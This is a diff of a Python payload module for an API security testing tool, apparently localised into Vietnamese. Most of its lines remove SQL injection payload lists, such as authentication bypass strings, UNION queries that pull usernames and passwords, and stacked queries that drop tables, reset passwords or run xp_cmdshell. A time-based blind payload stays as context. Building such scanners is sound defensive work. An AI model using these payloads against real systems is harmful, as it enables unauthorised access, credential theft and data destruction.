@@ -1,13 +1,10 @@
 """
-©AngelaMos | 2025
-Security testing payloads for various attack vectors
+Payload kiểm thử công cụ API Testing
 """
 
 
 class SQLiPayloads:
-    """
-    SQL Injection test payloads covering various database types and techniques
-    """
+   
 
     ERROR_SIGNATURES = {
         "mysql": [
@@ -44,34 +41,6 @@ class SQLiPayloads:
             "pl/sql",
         ],
     }
-
-    BASIC_AUTHENTICATION_BYPASS = [
-        "' OR '1'='1",
-        "' OR 1=1--",
-        "' OR 1=1#",
-        "' OR 1=1/*",
-        "admin'--",
-        "admin'#",
-        "admin'/*",
-        "' or 1=1--",
-        "' or 1=1#",
-        "' or 1=1/*",
-        ") or '1'='1--",
-        ") or ('1'='1--",
-    ]
-
-    UNION_BASED = [
-        "' UNION SELECT NULL--",
-        "' UNION SELECT NULL,NULL--",
-        "' UNION SELECT NULL,NULL,NULL--",
-        "' UNION ALL SELECT NULL--",
-        "' UNION ALL SELECT NULL,NULL--",
-        "1' UNION SELECT NULL,NULL,NULL--",
-        "1' UNION ALL SELECT table_name,NULL FROM information_schema.tables--",
-        "' UNION SELECT username,password FROM users--",
-        "' UNION SELECT NULL,version()--",
-        "' UNION SELECT NULL,database()--",
-    ]
 
     TIME_BASED_BLIND = [
         #MySQL / MariaDB 
@@ -110,66 +79,20 @@ class SQLiPayloads:
         #Oracle Database 
         "' AND 1=TO_NUMBER((SELECT banner FROM v$version WHERE ROWNUM=1))-- ",        
     ]
-
-    POSTGRES_ORDER_BY = [
-    "ASC OFFSET 0",
-
-    "ASC OFFSET CAST((SELECT version()) AS INTEGER)",
-
-    "ASC OFFSET CAST((SELECT CHR(116)||CHR(101)||CHR(115)||CHR(116)||CHR(49)||CHR(50)||CHR(51)) AS INTEGER)",
-
-    "ASC OFFSET CAST((SELECT table_name FROM information_schema.tables WHERE table_schema=CHR(112)||CHR(117)||CHR(98)||CHR(108)||CHR(105)||CHR(99) LIMIT 1) AS INTEGER)",
-    ]
-
-    STACKED_QUERIES = [
-        "'; DROP TABLE users--",
-        "'; INSERT INTO users VALUES('hacker','password')--",
-        "'; UPDATE users SET password='hacked'--",
-        "'; EXEC xp_cmdshell('whoami')--",
-        "'; CREATE TABLE test(id INT)--",
-    ]
-
-    COMMENT_VARIATIONS = [
-        "admin'--",
-        "admin'#",
-        "admin'/*",
-        "admin'-- -",
-        "admin';--",
-        "admin';#",
-    ]
-
     @classmethod
     def get_all_payloads(cls) -> list[str]:
-        """
-        Get all SQLi payloads combined
-
-        Returns:
-            list[str]: All SQLi test payloads
-        """
         return (
-            cls.BASIC_AUTHENTICATION_BYPASS + cls.UNION_BASED +
-            cls.TIME_BASED_BLIND + cls.BOOLEAN_BASED_BLIND +
-            cls.ERROR_BASED + cls.STACKED_QUERIES +
-            cls.COMMENT_VARIATIONS
+            cls.TIME_BASED_BLIND + cls.BOOLEAN_BASED_PAIRS +
+            cls.ERROR_BASED 
         )
 
     @classmethod
     def get_error_signatures(cls) -> dict[str, list[str]]:
-        """
-        Get error signatures for detecting database types
-
-        Returns:
-            dict[str, list[str]]: Database error signature mappings
-        """
+        
         return cls.ERROR_SIGNATURES
     @classmethod
     def get_boolean_pairs(cls) -> list[tuple[str, str]]:
-        """
-        Get paired True/False payloads for boolean-based testing
         
-        Returns:
-            list[tuple[str, str]]: Pairs of (true_payload, false_payload)
-        """
         return cls.BOOLEAN_BASED_PAIRS
 
 
